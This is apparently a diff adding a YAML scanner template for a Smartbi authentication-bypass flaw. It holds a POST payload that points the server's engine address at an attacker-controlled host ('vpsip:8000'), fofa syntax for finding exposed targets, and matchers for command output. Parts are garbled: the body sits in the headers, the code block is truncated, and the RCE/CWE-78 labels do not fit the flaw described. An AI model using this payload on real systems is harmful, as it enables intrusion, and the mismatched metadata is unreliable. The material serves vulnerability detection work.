@@ -1,0 +1,135 @@
+Id:
+VulnIde: 'vuln-Tss-6949'
+Name: 'S9-2Smartbi-PermissionAC'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/smartbi/smartbix/api/monitor/setEngineAddress'
+    Headers: |-
+      Content-Type: application/json
+      http: //vpsip:8000
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】S9-2Smartbi-PermissionAC
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ES9-2Smartbi-PermissionAC%3C/h1%3E
+  %3Ch3%3E漏洞描述：%3C/h3%3E
+  %3Cp%3ESmartbi大数据分析产品融合BI定义的所有阶段，对接各种业务数据库、数据仓库和大数据分析平台，进行加工处理、分析挖掘和可视化展现；满足所有用户的各种数据分析应用需求，如大数据分析、可视化分析、探索式分析、复杂报表、应用分享等Smartbi在安装时会内置几个用户，在使用特定接口时，可绕过用户身份认证机制获取其身份凭证，随后可使用获取的身份凭证调用后台接口，可能导致敏感信息泄露和代码执行。%3C/p%3E
+  %3Ch3%3E# 网站图片:%3C/h3%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972365288548.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E网络测绘:%3C/h3%3E
+  %3Ch3%3E# fofa语法：%3C/h3%3E
+  %3Cp%3Eapp="SMARTBI"%3C/p%3E
+  %3Ch3%3E漏洞复现:%3C/h3%3E
+  %3Cp%3Epayload：%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /smartbi/smartbix/api/monitor/setEngineAddress HTTP/1.1
+  Host: your-ip
+  Content-Type: application/json
+  http://vpsip:8000
+  %3C/pre%3E
+  # S9-2Smartbi-PermissionAC
+  ### 漏洞描述：
+   Smartbi大数据分析产品融合BI定义的所有阶段，对接各种业务数据库、数据仓库和大数据分析平台，进行加工处理、分析挖掘和可视化展现；满足所有用户的各种数据分析应用需求，如大数据分析、可视化分析、探索式分析、复杂报表、应用分享等Smartbi在安装时会内置几个用户，在使用特定接口时，可绕过用户身份认证机制获取其身份凭证，随后可使用获取的身份凭证调用后台接口，可能导致敏感信息泄露和代码执行。
+  ### # 网站图片:
+  ![image](https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972365288548.png)
+  ### 网络测绘:
+  ### # fofa语法：
+    app="SMARTBI"
+  ### 漏洞复现:
+  payload：
+  ```http
+  POST /smartbi/smartbix/api/monitor/setEngineAddress HTTP/1.1
+  Host: your-ip
+  Content-Type: a
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-17425）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=117425
+  https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972365288548.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: S9-2Smartbi-PermissionAC
+    Description: |
+      【语料描述】S9-2Smartbi-PermissionAC
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ES9-2Smartbi-PermissionAC%3C/h1%3E
+      %3Ch3%3E漏洞描述：%3C/h3%3E
+      %3Cp%3ESmartbi大数据分析产品融合BI定义的所有阶段，对接各种业务数据库、数据仓库和大数据分析平台，进行加工处理、分析挖掘和可视化展现；满足所有用户的各种数据分析应用需求，如大数据分析、可视化分析、探索式分析、复杂报表、应用分享等Smartbi在安装时会内置几个用户，在使用特定接口时，可绕过用户身份认证机制获取其身份凭证，随后可使用获取的身份凭证调用后台接口，可能导致敏感信息泄露和代码执行。%3C/p%3E
+      %3Ch3%3E# 网站图片:%3C/h3%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240910/1725972365288548.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E网络测绘:%3C/h3%3E
+      %3Ch3%3E# fofa语法：%3C/h3%3E
+      %3Cp%3Eapp="SMARTBI"%3C/p%3E
+      %3Ch3%3E漏洞复现:%3C/h3%3E
+      %3Cp%3Epayload：%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /smartbi/smartbix/api/monitor/setEngineAddress HTTP/1.1
+      Host: your-ip
+      Content-Type: application/json
+      http://vpsip:8000
+      %3C/pre%3E
+      # S9-2Smartbi-PermissionAC
+      ### 漏洞描述：
+       Smartbi大数据分析产品融合BI定义的所有阶段，对接各种业务数据库、数据仓库和大数据分析平台，进行加工处理、分析挖掘和可视化展现；满足所有用户的各种数据分析应用需求，如大数据分析、可视化分析、探索式分析、复杂报表、应用分享等Smartbi在安装时会内置几个用户，在使用特定接口时，可绕过用户身份认证机制获取其身份凭证，随后可使用获取的身份凭证调用后台接口，可能导致敏感信息泄露和代码执行。
+      ### # 网站图片:
+      ![image](https://poc.xsssql.com/ueditor/php/upload/image/20240910/1725972365288548.png)
+      ### 网络测绘:
+      ### # fofa语法：
+        app="SMARTBI"
+      ### 漏洞复现:
+      payload：
+      ```http
+      POST /smartbi/smartbix/api/monitor/setEngineAddress HTTP/1.1
+      Host: your-ip
+      Content-Type: a
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-17425）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-17425)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-17425). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
